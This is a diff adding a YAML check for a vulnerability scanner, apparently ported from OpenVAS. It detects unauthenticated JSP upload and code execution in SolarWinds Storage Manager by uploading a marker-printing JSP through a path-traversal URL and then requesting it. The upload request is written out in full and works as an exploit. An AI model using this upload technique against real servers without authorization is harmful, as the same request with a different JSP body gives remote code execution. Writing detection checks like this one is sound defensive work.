@@ -1,0 +1,122 @@
+# SolarWinds Storage Manager — unauthenticated JSP upload (ProcessFileUpload.jsp) leading to code execution
+#
+# The Storage Manager web server (default port 9000) accepts an unauthenticated multipart upload on
+# /images/../jsp/ProcessFileUpload.jsp and stores it in the web root, where a .jsp file is then executed.
+#
+# Detection (QoD 97, intrusive: writes a small file to the web root):
+#   1. The start page title must be "SolarWinds - Storage Manager".
+#   2. A JSP file named _noctis<random>_.jsp is uploaded; it prints "NOCTIS" followed by the product of two random
+#      numbers, which only the server executing the JSP can compute. The upload must answer "Upload Successful".
+#   3. GET /images/../<file> must return that product. The raw "/images/../" path is sent over a plain socket
+#      because an HTTP client would normalise it away.
+#   The uploaded file cannot be removed by the check and is left in the web root; it only prints the marker.
+#
+# Ported from OpenVAS/Greenbone NVT 2014/gb_solarwinds_storage_manager_authentication_bypass_09_14.nasl (GPL-2.0-only).
+# Improvement over the NASL: the JSP computes a value instead of printing a constant, so a server that merely
+# reflects or stores the upload is not reported.
+uid: bb2a6072-9f81-45a8-847e-7a0a01cbe0bd
+name: "SolarWinds Storage Manager ProcessFileUpload.jsp unauthenticated file upload code execution"
+description: |
+  SolarWinds Storage Manager lets an unauthenticated user upload a JSP file through
+  /jsp/ProcessFileUpload.jsp and have it executed from the web root.
+
+  This check requires the Storage Manager start page, uploads a small JSP that prints the product of two random
+  numbers, and requests the uploaded file. The issue is reported when the upload is acknowledged and the reply
+  contains the computed product, which proves the uploaded code ran on the server. The uploaded file prints only
+  that marker and stays in the web root until it is removed.
+cves: []
+severity: high
+category: rce
+confidence_base: 0.30
+tags: [solarwinds, storage-manager, file-upload, rce, jsp, intrusive]
+services: [http, https]
+ports: [9000]
+author: noctis
+version: "1.0.0"
+references:
+  # OpenVAS/Greenbone NASL 2014/gb_solarwinds_storage_manager_authentication_bypass_09_14.nasl (GPL-2.0-only)
+  - "https://www.solarwinds.com/"
+
+steps:
+  - id: gen-marker
+    action: script
+    store_as: sc
+    code: |
+      let a = rand_int(1000, 9999);
+      let b = rand_int(1000, 9999);
+      let file = "_noctis" + rand_hex(6) + "_.jsp";
+      let body = "\r\n--_Part_316_1523688081_377140406\r\nContent-Disposition: form-data; name=\"ljyu\"; filename=\"" + file + "\"\r\nContent-Type: application/octet-stream\r\n\r\n<%@ page language=\"Java\" import=\"java.util.*\"%>\r\n<%\r\nout.println(\"NOCTIS\" + (" + a + " * " + b + "));\r\n%>\r\n\r\n--_Part_316_1523688081_377140406--\r\n";
+      #{ want: "NOCTIS" + (a * b), file: file, req: "POST /images/../jsp/ProcessFileUpload.jsp HTTP/1.1\r\nHost: " + target_host + "\r\nContent-Type: multipart/form-data; boundary=_Part_316_1523688081_377140406\r\nContent-Length: " + body.len() + "\r\nConnection: close\r\n\r\n" + body }
+
+  - id: init-fp
+    action: set_var
+    var_name: fp
+    var_value: {status: 0, body: ""}
+
+  - id: init-up
+    action: set_var
+    var_name: up
+    var_value: {banner: ""}
+
+  - id: init-run
+    action: set_var
+    var_name: run
+    var_value: {banner: ""}
+
+  - id: start-page
+    action: http_request
+    method: GET
+    path: "/"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    store_as: fp
+
+  - id: fingerprint
+    action: script
+    store_as: gate
+    code: |
+      #{ ok: fp.status == 200 && type_of(fp.body) == "string" && stridx(fp.body, "<title>SolarWinds - Storage Manager") >= 0 }
+
+  - id: upload
+    action: tcp_connect
+    port: "{{port}}"
+    send: "{{sc.req}}"
+    timeout_secs: 10
+    condition: "gate.ok"
+    store_as: up
+
+  - id: uploaded
+    action: script
+    store_as: upd
+    code: |
+      #{ ok: gate.ok && type_of(up.banner) == "string" && stridx(up.banner, "Upload Successful") >= 0 }
+
+  - id: run-file
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET /images/../{{sc.file}} HTTP/1.1\r\nHost: {{target_host}}\r\nConnection: close\r\n\r\n"
+    timeout_secs: 10
+    condition: "upd.ok"
+    store_as: run
+
+  - id: verdict
+    action: script
+    store_as: v
+    code: |
+      #{ ok: upd.ok && type_of(run.banner) == "string" && stridx(run.banner, sc.want) >= 0 }
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "SolarWinds Storage Manager unauthenticated JSP upload code execution"
+        description: "An unauthenticated upload to /jsp/ProcessFileUpload.jsp followed by a request for the uploaded JSP executed code on the Storage Manager server: the reply contains the product of two random numbers that only the server running the uploaded code can compute. The uploaded file stays in the web root."
+        remediation: "Upgrade SolarWinds Storage Manager to a fixed version, remove the uploaded file named {{sc.file}} from the web root, and do not expose the web interface to untrusted networks."
+        confidence_delta: 0.65
+        qod: 97
+        evidence: "POST /images/../jsp/ProcessFileUpload.jsp (JSP upload, then GET /images/../{{sc.file}}) returned the computed marker {{sc.want}}"
+      stop: true
